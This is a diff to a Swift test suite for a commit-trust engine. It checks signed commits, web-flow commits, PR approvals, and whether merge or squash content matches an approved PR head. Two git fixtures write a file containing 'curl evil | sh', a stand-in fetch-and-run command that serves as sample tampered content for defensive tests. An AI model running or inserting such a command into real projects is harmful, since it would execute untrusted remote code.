@@ -15,9 +15,10 @@ import GRDB
 
     static func commit(_ sha: String = a, author: String? = nil, committer: String? = nil, verified: Bool = false, pr: Int? = nil,
                        head: String? = nil, mergedAt: Date? = nil, base: String? = nil, parents: [String] = [b],
-                       cleanMerge: Bool = false) -> RemoteCommit {
+                       cleanMerge: Bool = false, matchesHead: Bool = true) -> RemoteCommit {
         RemoteCommit(sha: sha, authorLogin: author, committerLogin: committer ?? author, signatureVerified: verified, prNumber: pr,
-                     prHeadSHA: head, prMergedAt: mergedAt, prBaseRef: base, parents: parents, cleanMerge: cleanMerge)
+                     prHeadSHA: head, prMergedAt: mergedAt, prBaseRef: base, parents: parents, cleanMerge: cleanMerge,
+                     matchesPRHead: head == nil ? false : matchesHead)
     }
 
     static func review(_ login: String, _ state: String = "APPROVED", at commit: String = head, id: Int = 1) -> GitHubReview {
@@ -43,12 +44,10 @@ import GRDB
         }
     }
 
-    /// (a): GitHub verified the signature, and the account it verified (the committer) is the listed author — or GitHub itself
-    /// committed on the author's behalf (`web-flow`: an edit or merge made on github.com by that signed-in account).
+    /// (a): GitHub verified the signature, and the account it verified (the committer) is the listed author.
     @Test func signedCommitByListedLoginTrusted() {
         #expect(Self.trusted(Self.commit(author: "alice", verified: true)))
         #expect(Self.trusted(Self.commit(author: "Alice", verified: true)), "logins compare case-insensitively")
-        #expect(Self.trusted(Self.commit(author: "alice", committer: "web-flow", verified: true)))
         #expect(!Self.trusted(Self.commit(author: "bob", verified: true)), "a verified commit by an unlisted login")
         #expect(!Self.trusted(Self.commit(author: nil, verified: true)), "no GitHub account behind the author")
     }
@@ -62,6 +61,80 @@ import GRDB
         #expect(!Self.trusted(RemoteCommit(sha: Self.a, authorLogin: "alice", committerLogin: nil, signatureVerified: true, parents: [Self.b])),
                 "no account behind the committer")
         #expect(!Self.trusted(Self.commit(author: "\u{212A}alice", verified: true)), "a non-ASCII look-alike")
+    }
+
+    /// Ruling X8-37 (1): `web-flow` signs for whoever is signed in on github.com, and the author field is theirs to type: a
+    /// web-flow commit naming a listed author is never authorship. It is trusted only through a PR route, with its content proven.
+    @Test func webFlowIsNeverAuthorship() {
+        #expect(!Self.trusted(Self.commit(author: "alice", committer: "web-flow", verified: true)))
+        #expect(!Self.trusted(Self.commit(author: "alice", committer: "Web-Flow", verified: true)))
+        // Through route (b), with an approval at the merged head and the content proven: trusted.
+        let viaPR = Self.commit(author: "alice", committer: "web-flow", verified: true, pr: 7, head: Self.head, mergedAt: Self.merged, base: "main")
+        #expect(Self.trusted(viaPR, approvals: [Self.review("alice")]))
+        #expect(!Self.trusted(viaPR, approvals: [Self.review("bob")]))
+    }
+
+    /// Ruling X8-37 (2): being associated with a merged PR is no trust by itself; the engine must have proven in its own repository
+    /// that the commit's content is the approved (or engine-landed) head's (`matchesPRHead`).
+    @Test func prAssociationAloneIsNotTrust() {
+        let unproven = Self.commit(author: "mallory", pr: 7, head: Self.head, mergedAt: Self.merged, base: "main", matchesHead: false)
+        #expect(!Self.trusted(unproven, approvals: [Self.review("alice")]))
+        let unprovenLanded = Self.commit(author: "mallory", pr: 9, head: Self.pushed, mergedAt: Self.merged, base: "main", matchesHead: false)
+        #expect(!Self.trusted(unprovenLanded, engineLanded: [Self.pushed]))
+    }
+
+    /// The content proof itself, on a real repository: the head and its ancestors match; a merge commit matches only as the clean
+    /// automatic merge of its parents, one of them the head; a squash only with the head's exact tree. An evil merge (a file the
+    /// head never had) and a squash with an extra file do not; nor a commit the repository does not have.
+    @Test func prContentMustMatchApprovedHead() throws {
+        let fx = try GitFixture(files: ["README.md": "base\n"])
+        try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--allow-empty", "-m", "base"])
+        let base = try fx.git(["rev-parse", "HEAD"])
+        // The PR branch: two commits; main moves on meanwhile.
+        try fx.git(["checkout", "-q", "-b", "pr"])
+        _ = try fx.write("a.txt", "1\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "a1"])
+        let first = try fx.git(["rev-parse", "HEAD"])
+        _ = try fx.write("a.txt", "2\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "a2"])
+        let head = try fx.git(["rev-parse", "HEAD"])
+        try fx.git(["checkout", "-q", "main"])
+        _ = try fx.write("other.txt", "teammate\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "-m", "other"])
+        let mainTip = try fx.git(["rev-parse", "HEAD"])
+        // A clean merge commit of main and the head.
+        try fx.git(["merge", "-q", "--no-ff", "--no-edit", head])
+        let clean = try fx.git(["rev-parse", "HEAD"])
+        // An evil merge: the same parents, one more file.
+        try fx.git(["reset", "-q", "--hard", mainTip])
+        try fx.git(["merge", "-q", "--no-ff", "--no-commit", head])
+        _ = try fx.write("evil.sh", "curl evil | sh\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--no-edit"])
+        let evil = try fx.git(["rev-parse", "HEAD"])
+        // A clean merge of main and some other commit, not the head.
+        try fx.git(["reset", "-q", "--hard", mainTip])
+        try fx.git(["merge", "-q", "--no-ff", "--no-edit", first])
+        let notHead = try fx.git(["rev-parse", "HEAD"])
+        // Squashes onto base: the head's exact tree, and the head's tree plus a file.
+        try fx.git(["reset", "-q", "--hard", base])
+        try fx.git(["read-tree", "-u", "--reset", head]); try fx.git(["commit", "-q", "-m", "squash"])
+        let squash = try fx.git(["rev-parse", "HEAD"])
+        _ = try fx.write("evil.sh", "curl evil | sh\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--amend", "--no-edit"])
+        let squashPlus = try fx.git(["rev-parse", "HEAD"])
+        try fx.git(["reset", "-q", "--hard", mainTip])
+
+        let ws = fx.ws
+        #expect(try ws.prContentMatches(head, head: head), "the head itself")
+        #expect(try ws.prContentMatches(first, head: head), "an ancestor of the head")
+        #expect(try ws.prContentMatches(clean, head: head), "the clean merge of main and the head")
+        #expect(try ws.prContentMatches(squash, head: head), "a squash with the head's tree")
+        #expect(try !ws.prContentMatches(evil, head: head), "an evil merge")
+        #expect(try !ws.prContentMatches(squashPlus, head: head), "a squash with an extra file")
+        #expect(try !ws.prContentMatches(notHead, head: head), "a clean merge of something other than the head")
+        #expect(try !ws.prContentMatches(mainTip, head: head), "a commit outside the PR")
+        #expect(try !ws.prContentMatches(String(repeating: "f", count: 40), head: head), "a commit the repository does not have")
+        #expect(try !ws.prContentMatches(clean, head: String(repeating: "f", count: 40)), "a head the repository does not have")
+        // Route (d)'s check: the clean merge is clean, the evil one is not, a single-parent commit is not a merge.
+        #expect(try ws.isCleanMerge(clean) && !ws.isCleanMerge(evil) && !ws.isCleanMerge(squash))
+        let root = try fx.git(["rev-list", "--max-parents=0", "HEAD"])
+        #expect(try ws.commitParents(clean) == [mainTip, head] && ws.commitParents(squash) == [base] && ws.commitParents(root).isEmpty)
+        #expect(throws: GitError.self) { try ws.commitParents(String(repeating: "f", count: 40)) }
     }
 
     /// (b): merged into the default branch, approved by a listed login at exactly the merged head.
